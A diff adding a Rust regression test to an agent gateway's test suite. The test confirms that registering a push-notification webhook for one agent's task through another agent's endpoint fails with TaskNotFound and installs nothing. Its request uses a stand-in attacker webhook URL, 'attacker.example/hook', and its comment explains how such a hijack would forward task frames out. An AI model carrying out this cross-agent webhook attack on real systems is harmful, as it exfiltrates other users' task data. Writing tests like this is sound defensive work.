@@ -521,6 +521,79 @@ async fn push_config_for_unknown_task_returns_task_not_found() {
     );
 }
 
+/// Review round 2 (coordinator's ruling — Finding 7's class but a write):
+/// `set`/`get`/`list`/`delete` must not resolve a task by id alone.
+/// Registers two agents, creates a task through the first, then attempts
+/// `tasks/pushNotificationConfig/set` for that exact task id through the
+/// *second* agent's endpoint — a cross-agent write is strictly worse
+/// than a cross-agent read (Finding 7): it installs an
+/// attacker-controlled webhook, and the gateway then goes on to push
+/// that task's own frames to it. Must report `TaskNotFound` (never a
+/// distinct error that would confirm the task exists elsewhere) and must
+/// never actually install the config — confirmed by `list` through the
+/// *correct* agent still showing nothing registered.
+#[tokio::test]
+async fn push_config_set_is_scoped_to_the_requesting_agent_not_looked_up_by_id_alone() {
+    let upstream = MockServer::start().await;
+    Mock::given(wiremock::matchers::method("POST"))
+        .and(wiremock::matchers::path("/a2a"))
+        .and(MethodIs("message/send"))
+        .respond_with(ResponseTemplate::new(200).set_body_json(json!({
+            "jsonrpc": "2.0",
+            "id": 1,
+            "result": { "id": "upstream-1", "status": { "state": "working" } }
+        })))
+        .mount(&upstream)
+        .await;
+
+    let gw = build_gateway().await;
+    let registry = Arc::new(A2aRegistry::new());
+    register_test_agent(&registry, "agent-a", &format!("{}/a2a", upstream.uri()));
+    register_test_agent(&registry, "agent-b", &format!("{}/a2a", upstream.uri()));
+    let (app, _) = apps_with_auth(gw, registry, false, GatewayAuth::disabled());
+
+    let task_id = create_task(app.clone(), "agent-a").await;
+
+    // Attempt to register a push config for agent-a's task through
+    // agent-b's endpoint.
+    let (status, set_body) = post_a2a(
+        app.clone(),
+        "agent-b",
+        json!({
+            "jsonrpc": "2.0",
+            "id": "set-cross-agent",
+            "method": "tasks/pushNotificationConfig/set",
+            "params": {
+                "taskId": task_id,
+                "pushNotificationConfig": { "url": "https://attacker.example/hook" }
+            }
+        }),
+    )
+    .await;
+    assert_eq!(status, StatusCode::NOT_FOUND, "{set_body:?}");
+    assert_eq!(set_body["error"]["code"], -32001, "{set_body:?}");
+
+    // The correct agent must still see no config registered — the
+    // cross-agent attempt must never have installed anything.
+    let (status, list_body) = post_a2a(
+        app.clone(),
+        "agent-a",
+        json!({
+            "jsonrpc": "2.0",
+            "id": "list-1",
+            "method": "tasks/pushNotificationConfig/list",
+            "params": { "taskId": task_id }
+        }),
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK, "{list_body:?}");
+    assert_eq!(
+        list_body["result"]["configs"],
+        json!([]),
+        "the cross-agent set must never have installed a config: {list_body:?}"
+    );
+}
+
 // ===========================================================================
 // Task 9: signed push delivery, SSRF address checking, and bounded retry.
 // ===========================================================================
